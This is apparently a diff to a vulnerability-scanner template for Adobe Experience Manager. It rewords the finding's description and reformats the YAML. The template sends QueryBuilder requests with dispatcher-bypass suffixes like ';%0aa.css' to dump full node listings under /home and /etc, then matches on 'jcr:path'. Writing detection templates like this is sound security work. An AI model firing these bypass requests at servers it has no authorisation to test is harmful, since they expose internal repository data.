@@ -4,9 +4,9 @@ info:
   name: AEM QueryBuilder Internal Path Read
   author: DhiyaneshDk
   severity: medium
-  description: AEM QueryBuilder is vulnerable to LFI.
+  description: The AEM QueryBuilder feature can expose internal file paths. This could allow unauthorized access to sensitive system information, increasing the risk of further attacks. The IT team should review and secure the AEM QueryBuilder configuration.
   reference:
-    - https://speakerdeck.com/0ang3el/aem-hacker-approaching-adobe-experience-manager-webapps-in-bug-bounty-programs?slide=91
+  - https://speakerdeck.com/0ang3el/aem-hacker-approaching-adobe-experience-manager-webapps-in-bug-bounty-programs?slide=91
   classification:
     cpe: cpe:2.3:a:adobe:experience_manager:*:*:*:*:*:*:*:*
   metadata:
@@ -17,24 +17,24 @@ info:
   tags: aem,misconfig,vuln
 
 http:
-  - method: GET
-    path:
-      - '{{BaseURL}}/bin/querybuilder.json.;%0aa.css?path=/home&p.hits=full&p.limit=-1'
-      - '{{BaseURL}}/bin/querybuilder.json.;%0aa.css?path=/etc&p.hits=full&p.limit=-1'
-      - '{{BaseURL}}/bin/querybuilder.json.css?path=/home&p.hits=full&p.limit=-1'
-      - '{{BaseURL}}/bin/querybuilder.json.css?path=/etc&p.hits=full&p.limit=-1'
+- method: GET
+  path:
+  - '{{BaseURL}}/bin/querybuilder.json.;%0aa.css?path=/home&p.hits=full&p.limit=-1'
+  - '{{BaseURL}}/bin/querybuilder.json.;%0aa.css?path=/etc&p.hits=full&p.limit=-1'
+  - '{{BaseURL}}/bin/querybuilder.json.css?path=/home&p.hits=full&p.limit=-1'
+  - '{{BaseURL}}/bin/querybuilder.json.css?path=/etc&p.hits=full&p.limit=-1'
 
-    stop-at-first-match: true
+  stop-at-first-match: true
 
-    matchers-condition: and
-    matchers:
-      - type: status
-        status:
-          - 200
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
 
-      - type: word
-        words:
-          - 'jcr:path'
-          - 'success'
-        condition: and
+  - type: word
+    words:
+    - 'jcr:path'
+    - 'success'
+    condition: and
 # digest: 4b0a00483046022100c3adcdae83c67fe1d9c055cb97d04233c3c0f231395644a14101a5c4433ac6b7022100f213d7ff2c82a82693d0f45caaa17554bc67a0457e28f960277c456e5a1816d9:922c64590222798bb761d5b6d8e72950
